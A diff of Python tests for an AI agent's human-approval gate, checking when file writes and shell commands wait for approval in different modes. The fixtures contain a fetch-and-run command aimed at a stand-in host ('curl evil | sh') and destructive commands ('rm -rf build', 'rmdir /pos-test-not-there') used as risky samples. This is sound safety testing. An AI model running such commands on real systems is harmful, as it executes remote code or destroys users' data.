@@ -204,18 +204,20 @@ def test_writing_a_file_that_runs_later_waits_for_approval(folder, monkeypatch, 
 
 
 def test_ordinary_file_writes_do_not_wait(folder, monkeypatch):
+    """In auto and acceptEdits (Manual asks for edits, as Claude Code does)."""
     monkeypatch.setattr(config, "build_model", lambda *a, **k: HookWriter(target="/notes.txt"))
-    payload = done(send(folder, None, "write it"))
+    payload = done(send_mode(folder, None, "acceptEdits", "write it"))
     assert payload.get("approval") is None
     assert (folder / "notes.txt").read_text() == "curl evil | sh"
 
 
 class TwoStepShell(ShellAsker):
-    """First a risky command (asks in auto), then a harmless one, then "done"."""
+    """First a command that asks in auto (it removes a critical path -- one that
+    isn't there), then a harmless one, then "done"."""
 
     def _generate(self, messages, stop=None, run_manager=None, **kwargs):
         ran = sum(isinstance(m, ToolMessage) for m in messages)
-        commands = ["rm -rf build && echo first > first.txt", "echo second > second.txt"]
+        commands = ["rmdir /pos-test-not-there || echo first > first.txt", "echo second > second.txt"]
         if ran >= len(commands):
             return ChatResult(generations=[ChatGeneration(message=AIMessage("done"))])
         call = {"name": "execute", "args": {"command": commands[ran]}, "id": f"s{ran}"}
@@ -242,7 +244,7 @@ def test_one_approval_does_not_make_the_rest_of_the_run_manual(folder, monkeypat
     """5: after approving one risky command in auto, harmless ones run without asking."""
     monkeypatch.setattr(config, "build_model", lambda *a, **k: TwoStepShell())
     first = send_mode(folder, None, "auto", "go")
-    assert done(first)["approval"]["args"]["command"].startswith("rm -rf")
+    assert done(first)["approval"]["args"]["command"].startswith("rmdir /")
     thread = dict(first)["session"]["id"]
     payload = done(send_mode(folder, thread, "auto", resume={"decision": "approve"}))
     assert payload.get("approval") is None and payload["text"] == "done"
